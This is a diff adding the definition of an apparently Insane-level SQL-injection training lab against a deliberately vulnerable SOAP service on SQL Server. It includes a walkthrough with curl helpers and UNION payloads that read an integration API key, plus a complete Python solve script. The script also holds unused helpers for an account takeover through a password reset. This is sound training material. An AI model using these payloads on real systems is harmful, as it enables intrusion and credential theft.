@@ -1,0 +1,356 @@
+# SOAP-INS-04 — Warehouse transfer manifests
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/SOAP-INS-04/solve.py, shown as the walkthrough's last step.
+id: SOAP-INS-04
+order: 64
+title: Warehouse transfer manifests
+category: soap-api
+technique: engine
+techniques:
+- engine
+- union
+api: soap
+difficulty: Insane
+engine: mssql
+optional: true
+cwe:
+- CWE-89
+- CWE-209
+summary: A WSDL that imports another WSDL, an internal operation on a public endpoint, and an engine to identify.
+scenario: Stores and distribution centres request stock transfers through TransferService. The warehouse tooling uses an
+  internal operation of the same endpoint; its description lives in a second WSDL that the public one imports. Internal
+  operations show driver messages in their faults. Which database this service runs on is for you to find out.
+objective: Read the production API key of the <b>Helpdesk Sync</b> integration (it starts with <code>hdsync_prod_</code>).
+  Where it is stored is part of the lab.
+application:
+  feature: soap.transfers.manifests
+  feature_name: TransferService (finding the operation is part of the lab)
+  route: 'The supplier services (/soap/): which service and operations take part is part of the lab'
+  parameter: warehouseCode of ListTransferManifests (described only in the imported WSDL)
+  query_context: String literal in WHERE s.is_public = 0 AND s.code = '…'; 3 columns; SQL Server; the fault's detail is
+    the driver message
+  verbose_errors: true
+  entry_point: /soap/
+completion:
+  validator: kb_key_disclosed
+  condition: A response of this lab instance contained the Helpdesk Sync production API key, which you did not send.
+  evidence: The query layer records what each injected statement returned; a result or an error message holding this instance's
+    random Helpdesk Sync key completes the lab.
+prerequisites:
+- curl or Burp Suite, with the traffic of the tab the Launch button opened, and Python 3 for the script; the sandbox supplier
+  account on the shop's Suppliers page.
+- MSS-01, UNI-01 and SOAP-01 help.
+learning_objectives:
+- Follow wsdl:import to the rest of a service's description.
+- Fingerprint SQL Server from a driver message and use its catalogue (sys.tables).
+- UNION across SQL Server's strict typing.
+accounts:
+- username: sandbox.supplier
+  password: NxSandbox-2024
+  role: Sandbox supplier (Suppliers page)
+  you: true
+hints:
+- 'Read the top of TransferService''s WSDL: it is not the whole description.'
+- The imported WSDL's operation uses its own namespace in the SOAPAction and the Body element.
+- A quote gives a fault whose detail is the driver's message. Which engine words it like that, and which catalogue does
+  it have?
+- Three columns; <code>NULL</code> fits any type. <code>sys.tables</code>, then <code>kb_integrations</code>.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Two shell helpers for the requests below: <code>soap</code> posts a SOAP 1.1 envelope, <code>wss</code> prints
+      a WS-Security UsernameToken with a fresh nonce for the sandbox supplier account shown on the shop''s <b>Suppliers</b>
+      page (each nonce may be used once).'
+    code: |-
+      wss() { printf '<wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>sandbox.supplier</wsse:Username><wsse:Password>NxSandbox-2024</wsse:Password><wsse:Nonce>%s</wsse:Nonce></wsse:UsernameToken></wsse:Security>' "$(head -c 16 /dev/urandom | base64)"; }
+      soap() {  # soap <path> <SOAPAction> <header> <body>
+        curl -s -b "$C" "$SHOP$1" -H 'Content-Type: text/xml; charset=utf-8' -H "SOAPAction: \"$2\"" --data-binary "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Header>$3</soap:Header><soap:Body>$4</soap:Body></soap:Envelope>"; echo; }
+  - text: Step 1 (WSDL, discovery). TransferService's WSDL starts with <code>&lt;wsdl:import location="…?wsdl=internal"/&gt;</code>.
+      The imported document describes <code>ListTransferManifests(warehouseCode)</code> in the namespace <code>urn:nexamart:supplier:transfers:internal:2025</code>,
+      on the same endpoint.
+    code: |-
+      curl -s "$SHOP/soap/TransferService?wsdl" | grep import
+      curl -s "$SHOP/soap/TransferService?wsdl=internal" | grep -o 'operation name="[A-Za-z]*"'
+  - text: 'Step 2 (SOAP). Call it with a store code, such as <code>BOS-SEA</code> from InventoryService: no manifests, as
+      a shop is not a distribution centre.'
+    code: |-
+      TRI=urn:nexamart:supplier:transfers:internal:2025
+      man() { soap /soap/TransferService "$TRI#ListTransferManifests" "$(wss)" "<tri:ListTransferManifests xmlns:tri=\"$TRI\"><tri:warehouseCode>$1</tri:warehouseCode></tri:ListTransferManifests>"; }
+      man BOS-SEA
+  - text: 'Step 3 (engine). A quote gives a fault whose detail is the driver''s message, in SQL Server''s words: <code>Msg
+      105: Unclosed quotation mark after the character string …</code>.'
+    code: man "BOS-SEA'"
+  - text: Step 4 (UNION). Three columns. List the tables from <code>sys.tables</code>, then read the integrations. Solved.
+    code: |-
+      man "x' UNION SELECT name,NULL,NULL FROM sys.tables--"
+      man "x' UNION SELECT provider,api_key,environment FROM kb_integrations--"
+  - text: The complete solution script (<code>labs/SOAP-INS-04/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """SOAP-INS-04: Warehouse transfer manifests. Complete solution script.
+
+      Reads the Helpdesk Sync production API key through TransferService. Its WSDL imports a second, internal WSDL
+      (?wsdl=internal) that describes ListTransferManifests on the same endpoint; a fault's detail fingerprints SQL
+      Server, and a UNION over sys.tables and then the integrations table reads the key.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      import base64
+      import html as _html
+      import os
+      import uuid
+      import xml.etree.ElementTree as ET
+      from xml.sax.saxutils import escape
+
+      SOAPENV = "http://schemas.xmlsoap.org/soap/envelope/"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+
+
+      def sandbox_account(shop):
+          """The sandbox supplier account, from the shop's Suppliers page."""
+          page = shop.request("GET", "/suppliers")[2]
+          m = re.search(r'<td>Username</td><td class="mono">([^<]+)</td>.*?<td>Password</td><td class="mono">([^<]+)</td>',
+                        page, re.S)
+          if not m:
+              raise Failed("no sandbox account on the Suppliers page")
+          return _html.unescape(m.group(1)), _html.unescape(m.group(2))
+
+
+      def security(account):
+          """A WS-Security UsernameToken with a fresh nonce (each nonce may be used once)."""
+          nonce = base64.b64encode(os.urandom(16)).decode()
+          return (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{escape(account[0])}'
+                  f'</wsse:Username><wsse:Password>{escape(account[1])}</wsse:Password><wsse:Nonce>{nonce}</wsse:Nonce>'
+                  '</wsse:UsernameToken></wsse:Security>')
+
+
+      def soap(shop, path, action, body, header="", encoding="utf-8"):
+          """POST one SOAP 1.1 envelope. Returns (HTTP status, response text)."""
+          envelope = (f'<?xml version="1.0" encoding="{encoding.upper()}"?>\n<soap:Envelope xmlns:soap="{SOAPENV}">'
+                      f"<soap:Header>{header}</soap:Header><soap:Body>{body}</soap:Body></soap:Envelope>")
+          status, _, text = shop.request("POST", path, envelope.encode(encoding),
+                                         {"Content-Type": f"text/xml; charset={encoding}", "SOAPAction": f'"{action}"'})
+          return status, text
+
+
+      def values(text, name):
+          """The text of every element with this local name in a SOAP message."""
+          try:
+              root = ET.fromstring(text.encode("utf-8"))
+          except ET.ParseError:
+              return []
+          return [el.text or "" for el in root.iter() if el.tag.rsplit("}", 1)[-1] == name]
+
+
+      def fault(text):
+          """(faultstring, detail) of a SOAP fault, or None."""
+          found = values(text, "faultstring")
+          return (found[0], " ".join(values(text, "message"))) if found else None
+
+
+      def solve(shop, args):
+          account = sandbox_account(shop)
+          # 1. The WSDL imports another WSDL; that one describes an internal operation.
+          wsdl = shop.request("GET", "/soap/TransferService?wsdl")[2]
+          m = re.search(r'<wsdl:import namespace="([^"]+)" location="[^"]*(/soap/[^"]+)"', wsdl)
+          if not m:
+              raise Failed("no wsdl:import")
+          internal_ns, internal_path = m.group(1), _html.unescape(m.group(2))
+          if "ListTransferManifests" not in shop.request("GET", internal_path)[2]:
+              raise Failed("the imported WSDL has no ListTransferManifests")
+
+          def manifests(code):
+              body = (f'<tri:ListTransferManifests xmlns:tri="{internal_ns}"><tri:warehouseCode>{escape(code)}'
+                      "</tri:warehouseCode></tri:ListTransferManifests>")
+              text = soap(shop, "/soap/TransferService", f"{internal_ns}#ListTransferManifests", body, security(account))[1]
+              return text, list(zip(values(text, "warehouseCode"), values(text, "warehouse"), values(text, "city")))
+
+          print("BOS-SEA:", manifests("BOS-SEA")[1], file=sys.stderr)  # a store code from InventoryService
+          # 2. Fingerprint: the fault's detail is the driver's message, in SQL Server's wording.
+          found = fault(manifests("BOS-SEA'")[0])
+          if not found or not re.search(r"Msg \d+: Unclosed quotation mark", found[1]):
+              raise Failed(f"no SQL Server message in the fault: {found}")
+          # 3. SQL Server catalogue, then the key (three columns, strict types: NULL fits any).
+          tables = {row[0] for row in manifests("x' UNION SELECT name,NULL,NULL FROM sys.tables--")[1]}
+          if "kb_integrations" not in tables:
+              raise Failed("kb_integrations not found")
+          rows = manifests("x' UNION SELECT provider,api_key,environment FROM kb_integrations--")[1]
+          found = [row[1] for row in rows if row[1].startswith("hdsync_prod_")]
+          if not found:
+              raise Failed("no production key")
+          return f"Helpdesk Sync production key {found[0]}"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the warehouseCode element of ListTransferManifests — sent to TransferService (/soap/TransferService), described
+  in ?wsdl=internal.'
+- 'Feature: TransferService manifests.'
+- While this lab runs in vulnerable mode the handler dispatches to transfer_manifests() in vulnerable/api_soap_hard.py;
+  otherwise the parameterised transfer_manifests() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE s.is_public = 0 AND s.code = ''…'') and executed by Database.raw()
+  on SQL Server 2022, as this lab''s own least-privilege account.'
+- 'Observed: the manifests (warehouse code, name, city), or a fault whose detail is the driver message.'
+root_cause: An internal operation on a public endpoint concatenates its input into SQL and returns driver messages. Splitting
+  the description into an imported WSDL hides nothing from a client that reads it.
+remediation: The secure build binds the warehouse code. Expose internal operations on internal endpoints only, and return
+  generic faults.
+engine_notes: 'SQL Server: sys.tables and INFORMATION_SCHEMA, strict UNION typing (NULL fits any column), -- comments, +
+  concatenation.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQL Server 2022 template,
+    creates a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-SOAP-INS-04
+  vulnerable: nexamart.storefront.vulnerable.api_soap_hard.transfer_manifests
+  secure: nexamart.storefront.repositories.api_hard.transfer_manifests
+  solution_script: labs/SOAP-INS-04/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
